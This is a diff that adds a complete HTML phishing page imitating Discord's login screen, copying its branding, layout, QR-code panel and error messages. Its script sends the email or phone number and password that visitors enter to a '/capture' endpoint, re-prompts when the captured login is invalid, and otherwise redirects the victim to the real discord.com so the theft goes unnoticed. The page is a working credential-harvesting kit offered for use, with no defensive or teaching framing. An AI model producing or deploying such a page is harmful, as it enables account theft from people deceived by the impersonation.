@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Discord | Your Place to Talk and Hang Out</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 256 256'%3E%3Crect width='256' height='256' rx='50' fill='%235865f2'/%3E%3Cpath fill='%23fff' d='M197.16 68.73c-15.09-6.92-31.24-11.97-48.11-14.88a.18.18 0 0 0-.19.09c-2.08 3.69-4.38 8.5-5.99 12.28a174.96 174.96 0 0 0-52.56 0c-1.61-3.86-3.99-8.59-6.08-12.28a.19.19 0 0 0-.19-.09c-16.87 2.91-33.02 7.97-48.11 14.88a.17.17 0 0 0-.08.07C10.3 100.13 4.08 130.23 7.12 159.9a.2.2 0 0 0 .08.14c19.24 14.12 37.89 22.71 56.21 28.38a.19.19 0 0 0 .2-.07c4.33-5.91 8.19-12.15 11.5-18.69a.19.19 0 0 0-.1-.26c-6.12-2.3-11.95-5.09-17.5-8.3a.19.19 0 0 1-.02-.31c1.18-.88 2.35-1.8 3.48-2.72a.18.18 0 0 1 .19-.02c36.71 16.75 76.46 16.75 112.74 0a.18.18 0 0 1 .19.02c1.13.93 2.3 1.84 3.48 2.72a.19.19 0 0 1-.01.31c-5.55 3.28-11.38 6-17.5 8.3a.19.19 0 0 0-.1.26c3.38 6.54 7.24 12.78 11.5 18.69a.19.19 0 0 0 .2.07c18.4-5.67 37.05-14.26 56.29-28.38a.19.19 0 0 0 .08-.13c3.64-37.66-6.1-70.36-25.81-99.31a.15.15 0 0 0-.08-.07ZM94.8 143.28c-8.6 0-15.69-7.89-15.69-17.59s6.95-17.59 15.69-17.59c8.82 0 15.83 7.97 15.69 17.59 0 9.7-6.95 17.59-15.69 17.59Zm58.01 0c-8.6 0-15.69-7.89-15.69-17.59s6.95-17.59 15.69-17.59c8.82 0 15.83 7.97 15.69 17.59 0 9.7-6.87 17.59-15.69 17.59Z'/%3E%3C/svg%3E">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'gg sans','Noto Sans','Helvetica Neue',Helvetica,Arial,sans-serif;background:#5865f2;color:#b5bac1;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px;overflow:hidden;position:relative}
+body::before{content:'';position:fixed;inset:0;background:linear-gradient(135deg,#5865f2 0%,#3c45a5 40%,#2b2d6e 70%,#1e1f22 100%);z-index:0}
+.discord-logo{position:fixed;top:24px;left:24px;z-index:2;display:flex;align-items:center;gap:8px}
+.discord-logo svg{width:34px;height:24px;fill:#fff}
+.discord-logo span{font-size:18px;font-weight:700;color:#fff;letter-spacing:-.2px}
+.card{background:#313338;border-radius:5px;padding:32px;width:100%;max-width:480px;box-shadow:0 2px 10px 0 rgba(0,0,0,.2);position:relative;z-index:1}
+@media(min-width:830px){
+.card{max-width:784px;display:flex;align-items:stretch}
+.form-section{flex:1;padding-right:32px}
+.qr-section{display:flex;flex-direction:column;align-items:center;justify-content:center;padding-left:32px;border-left:1px solid #4e5058;min-width:240px}
+}
+@media(max-width:829px){.qr-section{display:none}}
+.form-section{flex:1}
+h1{font-size:24px;font-weight:600;color:#f2f3f5;text-align:center;line-height:1.25;margin-bottom:8px}
+.subtitle{text-align:center;color:#b5bac1;font-size:16px;line-height:1.25;margin-bottom:20px}
+.field{margin-bottom:20px}
+.field-label{display:block;margin-bottom:8px;font-size:12px;font-weight:700;color:#b5bac1;text-transform:uppercase;letter-spacing:.02em;line-height:1.33}
+.field-label .req{color:#f23f42;padding-left:4px}
+.field.error .field-label{color:#f23f42}
+.dc-input{width:100%;height:40px;background:#1e1f22;border:none;border-radius:3px;padding:10px;font-size:16px;line-height:1.25;color:#dbdee1;outline:none;font-family:inherit;-webkit-appearance:none}
+.dc-input:focus{outline:none}
+.field.error .dc-input{border:1px solid #f23f42}
+.err-msg{color:#f23f42;font-size:12px;font-weight:400;font-style:italic;margin-top:4px;line-height:1.33;display:none}
+.err-msg.show{display:block}
+.forgot{display:inline-block;color:#00a8fc;font-size:14px;font-weight:400;text-decoration:none;margin-top:4px;line-height:1.29}
+.forgot:hover{text-decoration:underline}
+.dc-btn{width:100%;height:44px;background:#5865f2;color:#fff;border:none;border-radius:3px;font-size:16px;font-weight:500;font-family:inherit;cursor:pointer;margin-top:20px;line-height:24px;transition:background-color 170ms ease;-webkit-appearance:none}
+.dc-btn:hover{background:#4752c4}
+.dc-btn:active{background:#3c45a5}
+.dc-btn:disabled{opacity:.5;cursor:not-allowed}
+.signup-row{margin-top:4px;font-size:14px;color:#949ba4;line-height:1.29}
+.signup-row a{color:#00a8fc;text-decoration:none;font-weight:400}
+.signup-row a:hover{text-decoration:underline}
+.qr-section{text-align:center}
+.qr-box{width:176px;height:176px;background:#fff;border-radius:4px;padding:16px;display:flex;align-items:center;justify-content:center;margin-bottom:32px}
+.qr-box svg{width:100%;height:100%}
+.qr-title{font-size:24px;font-weight:600;color:#f2f3f5;line-height:1.2;margin-bottom:8px}
+.qr-desc{font-size:16px;color:#b5bac1;line-height:1.25}
+.qr-desc strong{font-weight:600;color:#f2f3f5}
+.passkey-link{display:block;color:#00a8fc;font-size:14px;text-decoration:none;margin-top:16px}
+.passkey-link:hover{text-decoration:underline}
+</style>
+</head>
+<body>
+<div class="discord-logo">
+<svg viewBox="0 0 256 199" xmlns="http://www.w3.org/2000/svg"><path d="M216.856 16.597A208.502 208.502 0 0 0 164.042 0c-2.275 4.113-4.933 9.646-6.766 14.046-19.692-2.961-39.203-2.961-58.533 0-1.832-4.4-4.55-9.933-6.846-14.046a207.809 207.809 0 0 0-52.855 16.638C5.618 67.147-3.443 116.4 1.087 164.956c22.169 16.555 43.653 26.612 64.775 33.193a161.094 161.094 0 0 0 13.873-22.848 136.413 136.413 0 0 1-21.846-10.632 108.636 108.636 0 0 0 5.356-4.237c42.122 19.702 87.89 19.702 129.51 0a131.66 131.66 0 0 0 5.355 4.237 136.07 136.07 0 0 1-21.886 10.653c4.006 8.02 8.638 15.671 13.873 22.848 21.142-6.581 42.646-16.637 64.815-33.213 5.316-56.288-9.08-105.09-38.056-148.36ZM85.474 135.095c-12.645 0-23.015-11.805-23.015-26.18s10.149-26.2 23.015-26.2c12.867 0 23.236 11.825 23.015 26.2.02 14.375-10.148 26.18-23.015 26.18Zm85.051 0c-12.645 0-23.015-11.805-23.015-26.18s10.148-26.2 23.015-26.2c12.866 0 23.236 11.825 23.015 26.2 0 14.375-10.149 26.18-23.015 26.18Z"/></svg>
+<span>Discord</span>
+</div>
+<div class="card">
+<div class="form-section">
+<h1>Welcome back!</h1>
+<p class="subtitle">We're so excited to see you again!</p>
+<form id="loginForm" autocomplete="off">
+<div class="field" id="emailWrap">
+<label class="field-label" for="emailField">Email or Phone Number<span class="req"> *</span></label>
+<input type="text" id="emailField" class="dc-input" autocomplete="username" required>
+</div>
+<div class="field" id="pwdWrap">
+<label class="field-label" for="passwordField">Password<span class="req"> *</span></label>
+<input type="password" id="passwordField" class="dc-input" autocomplete="current-password" required>
+<a href="#" class="forgot">Forgot your password?</a>
+</div>
+<div id="errMsg" class="err-msg">Login or password is invalid.</div>
+<button type="submit" id="signInBtn" class="dc-btn">Log In</button>
+<p class="signup-row">Need an account? <a href="#">Register</a></p>
+</form>
+</div>
+<div class="qr-section">
+<div class="qr-box">
+<svg viewBox="0 0 148 148" xmlns="http://www.w3.org/2000/svg">
+<rect width="148" height="148" fill="#fff"/>
+<g fill="#000">
+<rect x="4" y="4" width="44" height="44" rx="0"/><rect x="8" y="8" width="36" height="36" fill="#fff"/><rect x="16" y="16" width="20" height="20"/>
+<rect x="100" y="4" width="44" height="44"/><rect x="104" y="8" width="36" height="36" fill="#fff"/><rect x="112" y="16" width="20" height="20"/>
+<rect x="4" y="100" width="44" height="44"/><rect x="8" y="104" width="36" height="36" fill="#fff"/><rect x="16" y="112" width="20" height="20"/>
+<rect x="56" y="4" width="8" height="8"/><rect x="72" y="4" width="8" height="8"/><rect x="56" y="20" width="8" height="8"/>
+<rect x="80" y="12" width="8" height="8"/><rect x="56" y="36" width="8" height="8"/><rect x="72" y="28" width="8" height="8"/>
+<rect x="88" y="56" width="8" height="8"/><rect x="4" y="56" width="8" height="8"/><rect x="20" y="56" width="8" height="8"/>
+<rect x="36" y="56" width="8" height="8"/><rect x="56" y="56" width="8" height="8"/><rect x="72" y="56" width="8" height="8"/>
+<rect x="56" y="72" width="8" height="8"/><rect x="72" y="72" width="8" height="8"/><rect x="88" y="72" width="8" height="8"/>
+<rect x="104" y="72" width="8" height="8"/><rect x="56" y="88" width="8" height="8"/><rect x="80" y="88" width="8" height="8"/>
+<rect x="12" y="68" width="8" height="8"/><rect x="28" y="68" width="8" height="8"/><rect x="44" y="68" width="8" height="8"/>
+<rect x="68" y="68" width="8" height="8"/><rect x="84" y="68" width="8" height="8"/><rect x="100" y="56" width="8" height="8"/>
+<rect x="116" y="56" width="8" height="8"/><rect x="132" y="56" width="8" height="8"/><rect x="108" y="88" width="8" height="8"/>
+<rect x="124" y="88" width="8" height="8"/><rect x="140" y="88" width="8" height="8"/><rect x="56" y="100" width="8" height="8"/>
+<rect x="72" y="100" width="8" height="8"/><rect x="100" y="100" width="8" height="8"/><rect x="116" y="100" width="8" height="8"/>
+<rect x="132" y="100" width="8" height="8"/><rect x="56" y="116" width="8" height="8"/><rect x="88" y="108" width="8" height="8"/>
+<rect x="104" y="116" width="8" height="8"/><rect x="120" y="116" width="8" height="8"/><rect x="136" y="116" width="8" height="8"/>
+<rect x="56" y="132" width="8" height="8"/><rect x="88" y="132" width="8" height="8"/><rect x="108" y="132" width="8" height="8"/>
+<rect x="124" y="132" width="8" height="8"/><rect x="140" y="132" width="8" height="8"/>
+</g>
+<rect x="52" y="52" width="44" height="44" rx="8" fill="#5865f2"/>
+<path d="M63.5 67c2.46-1.13 5.1-1.96 7.87-2.43a.03.03 0 0 1 .03.01c.34.6.72 1.4.98 2.02a28.6 28.6 0 0 1 8.6 0c.26-.63.65-1.41.99-2.02a.03.03 0 0 1 .03-.01c2.76.47 5.4 1.3 7.87 2.43a.03.03 0 0 1 .01.01C94.96 72.12 95.82 77.27 95.4 82.13a.03.03 0 0 1-.01.02 32.52 32.52 0 0 1-9.2 4.64.03.03 0 0 1-.03-.01A23.35 23.35 0 0 1 84.28 83.72a.03.03 0 0 1 .02-.04c1-.37 1.95-.83 2.86-1.36a.03.03 0 0 0 0-.05c-.19-.14-.38-.29-.57-.44a.03.03 0 0 0-.03 0 23.17 23.17 0 0 1-18.44 0 .03.03 0 0 0-.03 0c-.18.15-.38.3-.57.45a.03.03 0 0 0 0 .05c.91.52 1.86.98 2.86 1.36a.03.03 0 0 1 .02.04 22.05 22.05 0 0 1-1.88 3.06.03.03 0 0 1-.03.01A32.41 32.41 0 0 1 59.3 82.15a.03.03 0 0 1-.01-.02c-.6-6.16 1-11.52 4.22-16.26a.02.02 0 0 1 .01-.01Z M70.63 79.05c1.41 0 2.57-1.29 2.57-2.88s-1.14-2.88-2.57-2.88c-1.44 0-2.59 1.3-2.57 2.88 0 1.59 1.14 2.88 2.57 2.88Zm9.5 0c1.41 0 2.57-1.29 2.57-2.88s-1.14-2.88-2.57-2.88c-1.44 0-2.59 1.3-2.57 2.88 0 1.59 1.13 2.88 2.57 2.88Z" fill="#fff"/>
+</svg>
+</div>
+<div class="qr-title">Log in with QR Code</div>
+<p class="qr-desc">Scan this with the <strong>Discord mobile app</strong> to log in instantly.</p>
+<a href="#" class="passkey-link">Or, sign in with a passkey</a>
+</div>
+</div>
+<script>
+(function(){
+  var emailField = document.getElementById('emailField');
+  var passwordField = document.getElementById('passwordField');
+  var signInBtn = document.getElementById('signInBtn');
+  var errMsg = document.getElementById('errMsg');
+  var emailWrap = document.getElementById('emailWrap');
+  var pwdWrap = document.getElementById('pwdWrap');
+
+  [emailField, passwordField].forEach(function(inp){
+    inp.addEventListener('input', function(){
+      errMsg.classList.remove('show');
+      emailWrap.classList.remove('error');
+      pwdWrap.classList.remove('error');
+    });
+  });
+
+  document.getElementById('loginForm').addEventListener('submit', function(e){
+    e.preventDefault();
+    var u = emailField.value.trim();
+    var p = passwordField.value;
+    if (!u || !p) return;
+    signInBtn.disabled = true;
+    signInBtn.textContent = 'Logging in...';
+    fetch('/capture', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({username: u, password: p})
+    })
+    .then(function(r){ return r.ok ? r.json() : {}; })
+    .then(function(data){
+      if (data.status === 'invalid') {
+        errMsg.textContent = 'Login or password is invalid.';
+        errMsg.classList.add('show');
+        emailWrap.classList.add('error');
+        pwdWrap.classList.add('error');
+        passwordField.value = '';
+        signInBtn.disabled = false;
+        signInBtn.textContent = 'Log In';
+        passwordField.focus();
+      } else {
+        window.location.href = data.redirect || 'https://discord.com/login';
+      }
+    })
+    .catch(function(){ window.location.href = 'https://discord.com/login'; });
+  });
+
+  document.querySelectorAll('a[href="#"]').forEach(function(a){
+    a.addEventListener('click', function(e){ e.preventDefault(); });
+  });
+})();
+</script>
+</body>
+</html>
